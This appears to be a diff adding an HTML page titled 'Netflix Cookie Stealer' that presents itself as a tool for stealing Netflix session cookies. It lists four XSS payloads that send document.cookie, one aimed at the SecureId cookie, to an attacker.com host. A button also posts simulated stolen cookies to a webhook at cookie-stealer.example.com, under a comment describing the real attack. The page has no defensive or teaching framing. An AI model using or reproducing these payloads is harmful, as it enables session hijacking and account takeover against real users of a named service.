@@ -1,0 +1,57 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Netflix Cookie Stealer</title>
+    <style>
+        body { font-family: Arial; background: #141414; color: white; padding: 20px; }
+        .cookie-box { background: #222; padding: 15px; margin: 10px 0; border-radius: 5px; }
+        .steal-btn { background: #e50914; color: white; border: none; padding: 10px 20px; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <h1>🎬 Netflix Cookie Stealer</h1>
+    <p>Inject XSS payloads to steal Netflix session cookies.</p>
+    
+    <div class="cookie-box">
+        <h3>XSS Payloads:</h3>
+        <pre id="payloads"></pre>
+    </div>
+    
+    <button class="steal-btn" onclick="stealCookies()">🍪 Steal Cookies</button>
+    
+    <div class="cookie-box">
+        <h3>Stolen Cookies:</h3>
+        <div id="stolen-cookies"></div>
+    </div>
+    
+    <script>
+        // Display available payloads
+        const payloads = [
+  "<script>fetch('https://attacker.com/steal?c='+document.cookie)</script>",
+  "<script>fetch('https://attacker.com/steal?c='+btoa(document.cookie))</script>",
+  "<script>fetch('https://attacker.com/steal?secure='+document.cookie.match(/SecureId=([^;]+)/)?.[1])</script>",
+  "<img src='https://attacker.com/beacon?c='+document.cookie>"
+];
+        document.getElementById('payloads').textContent = JSON.stringify(payloads, null, 2);
+        
+        function stealCookies() {
+            // Simulate cookie theft
+            const fakeCookies = {
+                SecureId: 'stolen_' + Math.random().toString(36).substr(2, 16),
+                NetflixId: 'v&ft_stolen_' + Math.random().toString(36).substr(2, 32),
+                authCookie: Date.now() + '|victim|stolen_token'
+            };
+            
+            const box = document.getElementById('stolen-cookies');
+            box.innerHTML += '<div class="cookie-box">' + JSON.stringify(fakeCookies, null, 2) + '</div>';
+            
+            // In real attack: send to attacker server
+            fetch('https://cookie-stealer.example.com/webhook', {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(fakeCookies)
+            });
+        }
+    </script>
+</body>
+</html>
